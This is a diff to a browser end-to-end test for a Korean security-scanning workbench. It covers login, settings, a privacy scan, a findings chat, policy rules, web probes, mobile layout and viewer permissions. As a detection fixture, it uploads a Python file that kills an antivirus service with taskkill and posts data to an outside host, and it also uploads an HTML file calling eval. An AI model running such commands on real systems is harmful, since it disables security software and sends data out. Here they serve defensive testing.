@@ -37,9 +37,10 @@ def main():
             page.fill("#login-password", WorkbenchTests.admin_password)
             page.click("#login-submit")
             page.wait_for_url(base + "/")
-            page.wait_for_selector(".skill-option")
+            page.wait_for_selector(".skill-group")
+            assert page.locator("#side-nav .nav-item").count() == 3
             assert page.locator("#user-name").inner_text() == "테스트 관리자"
-            assert page.locator(".skill-option").count() == 7
+            assert page.locator(".skill-option").count() == 11
             page.screenshot(path=str(output / "source-desktop.png"), full_page=True)
             assert page.locator("#folder-upload").count() == 1
             assert page.locator("#browse-source").count() == 0
@@ -54,19 +55,22 @@ def main():
             page.locator("#setting-llm-enabled").check()
             page.locator("#setting-target-name").fill("합성 데이터 테스트 앱")
             page.locator("#setting-site-url").fill(WorkbenchTests.site)
+            page.locator("#setting-approved-hosts").fill("mogef.go.kr")
             page.locator("#save-settings").click()
             page.wait_for_function("() => document.getElementById('toast').textContent.includes('설정을 저장')")
             page.screenshot(path=str(output / "settings-desktop.png"), full_page=True)
 
-            # Upload a ZIP via the source interface, then scan it in the privacy tab.
+            # Upload a ZIP via the source interface, then run only its privacy check.
             page.locator("#side-nav [data-view='source']").click()
             zipped = io.BytesIO()
             with zipfile.ZipFile(zipped, "w") as z:
                 z.writestr("src/contacts.txt", "synthetic@example.test\n010-1234-5678\n900101-1234567\n")
             page.locator("#zip-upload").set_input_files({"name": "synthetic-project.zip", "mimeType": "application/zip", "buffer": zipped.getvalue()})
             page.wait_for_function("() => document.getElementById('upload-status').textContent.includes('준비 완료')")
-            page.locator("#tab-privacy").click()
-            assert page.locator(".skill-option").count() == 1
+            page.locator("[data-skill-group='source']").uncheck()
+            page.locator("[data-skill-group='ai']").uncheck()
+            page.locator("[data-skill-group='policy']").uncheck()
+            assert page.locator("[data-skill]:checked").count() == 1
             page.locator("#use-llm").check()
             page.locator("#start-scan").click()
             page.wait_for_selector(".job-status-icon.completed", timeout=15000)
@@ -105,10 +109,52 @@ def main():
             report = json.loads(report_file.read_text())
             assert len(report["findings"]) == 3
             assert "synthetic@example.test" not in report_file.read_text()
-            page.screenshot(path=str(output / "privacy-desktop.png"), full_page=True)
+            page.screenshot(path=str(output / "results-desktop.png"), full_page=True)
+
+            # Ask about one finding, then ask a follow-up with the keyboard.
+            page.locator(".finding-link").first.click()
+            page.locator("#ask-finding").click()
+            assert "질문 대상" in page.locator("#chat-target").inner_text()
+            page.locator(".chat-suggest button").first.click()
+            page.wait_for_selector("#chat-log .llm-report-text")
+            page.locator("#chat-input").fill("두 번째 질문")
+            page.locator("#chat-input").press("Enter")
+            page.wait_for_function("() => document.querySelectorAll('#chat-log .llm-report-text').length === 2")
+            assert page.locator(".result-table").is_visible()
+            page.locator(".results-card").scroll_into_view_if_needed()
+            page.screenshot(path=str(output / "chat-desktop.png"))
+            page.set_viewport_size({"width": 390, "height": 844})
+            assert page.locator("#chat-input").is_visible()
+            page.screenshot(path=str(output / "chat-mobile.png"))
+            page.locator("#chat-close").click()
+            assert not page.locator("#chat-panel").is_visible()
+            page.set_viewport_size({"width": 1440, "height": 1100})
+            # A single HTML file can be uploaded as source.
+            page.locator("#zip-upload").set_input_files({"name": "도구.html", "mimeType": "text/html", "buffer": b"<html><script>eval(x)</script></html>"})
+            page.wait_for_function("() => document.getElementById('upload-status').textContent.includes('도구.html · 1개 파일 준비 완료')")
+            # Development rules: six items, each filtering the list.
+            script = b'import subprocess, requests\nsubprocess.run(["taskkill", "/IM", "V3Svc.exe"])\nrequests.post("https://up.datahub-kr.com/x")\nrequests.get("https://www.mogef.go.kr/")\n'
+            zipped = io.BytesIO()
+            with zipfile.ZipFile(zipped, "w") as z:
+                z.writestr("app.py", script)
+            page.locator("#zip-upload").set_input_files({"name": "rules.zip", "mimeType": "application/zip", "buffer": zipped.getvalue()})
+            page.wait_for_function("() => document.getElementById('upload-status').textContent.includes('rules.zip · 1개')")
+            page.locator("[data-skill-group='privacy']").uncheck()
+            page.locator("[data-skill-group='policy']").check()
+            page.locator("#use-llm").uncheck()
+            page.locator("#start-scan").click()
+            page.wait_for_selector("[data-policy]")
+            assert page.locator("[data-policy]").count() == 6
+            assert page.locator(".result-table tbody tr").count() == 2
+            page.locator("[data-policy='6']").click()
+            assert page.locator(".result-table tbody tr").count() == 1
+            assert "보안프로그램" in page.locator(".result-table tbody").inner_text()
+            page.locator("[data-policy='6']").click()
+            page.screenshot(path=str(output / "policy-desktop.png"), full_page=True)
 
             # Eight built-in web tests, without any data-modifying target requests.
-            page.locator("#tab-web").click()
+            page.locator("#side-nav [data-view='web']").click()
+            page.locator("[data-group='web'] .skill-text").first.click()
             page.locator("[data-skill='integrating-dast-with-owasp-zap-in-pipeline']").uncheck()
             page.locator("#api-details summary").click()
             page.locator("#auth-mode").select_option("bearer")
@@ -121,31 +167,27 @@ def main():
             page.locator("#authorized").check()
             page.locator("#use-llm").uncheck()
             page.locator("#start-scan").click()
-            page.wait_for_function("() => document.querySelectorAll('.check-chip.completed').length === 9", timeout=15000)
+            page.wait_for_function("() => document.querySelectorAll('.check-chip.completed').length === 10", timeout=15000)
             assert "token-user-A" not in page.locator("#result-content").inner_text()
             page.locator("#api-details summary").click()
             page.screenshot(path=str(output / "web-desktop.png"), full_page=True)
 
             # Mobile tab navigation and layout must stay within the viewport.
             page.set_viewport_size({"width": 390, "height": 844})
-            page.locator("#tab-ai").click()
-            assert page.locator(".skill-option").count() == 2
+            page.locator(".tabs [data-view='advisory']").click()
+            assert page.locator("#advisory-view").is_visible()
+            page.locator(".tabs [data-view='source']").click()
             assert page.locator("#source-target").is_visible()
-            assert "실행하지 않고" in page.locator("#target-footer-text").inner_text()
-            page.locator("#tab-privacy").click()
-            assert page.locator("#privacy-selector").is_visible()
-            page.locator("[data-privacy-target='both']").click()
-            assert page.locator("#source-target").is_visible()
+            page.locator(".tabs [data-view='web']").click()
             assert page.locator("#site-target").is_visible()
-            assert page.locator("#privacy-pages-group").is_visible()
             page.locator("#page-paths").fill("/privacy-extra")
             overflow = page.evaluate("() => document.documentElement.scrollWidth > window.innerWidth")
             assert not overflow, "Mobile document overflows horizontally"
-            page.screenshot(path=str(output / "privacy-mobile.png"), full_page=True)
+            page.screenshot(path=str(output / "web-mobile.png"), full_page=True)
             page.locator(".top-settings").click()
             assert page.locator("#setting-base-url").is_visible()
             page.locator(".breadcrumb-home").click()
-            assert page.locator("#tab-source").is_visible()
+            assert page.locator("#source-target").is_visible()
 
             # User management: create a viewer, then confirm the viewer cannot see admin or scan controls.
             page.set_viewport_size({"width": 1440, "height": 1100})
@@ -172,7 +214,7 @@ def main():
             page.fill("#change-confirm", "viewer-new-pass-9")
             page.click("#change-form button[type=submit]")
             page.wait_for_url(base + "/")
-            page.wait_for_selector(".skill-option")
+            page.wait_for_selector(".skill-group")
             assert not page.locator("#start-scan").is_visible()
             assert not page.locator(".nav-item[data-view='settings']").is_visible()
             assert not page.locator(".nav-item[data-view='users']").is_visible()
@@ -181,7 +223,7 @@ def main():
             browser.close()
         assert not errors, errors
         assert not violations, violations
-        print("PASS: tabs, folder picker, ZIP upload, models, saved settings, privacy/LLM, web probes, AI/MCP, filtering, details, JSON export, mobile layout, login, user management, viewer role")
+        print("PASS: menus, folder picker, ZIP upload, models, saved settings, privacy/LLM, web probes, AI/MCP, filtering, details, JSON export, mobile layout, login, user management, viewer role")
         print("Screenshots:", output.resolve())
     finally:
         WorkbenchTests.tearDownClass()
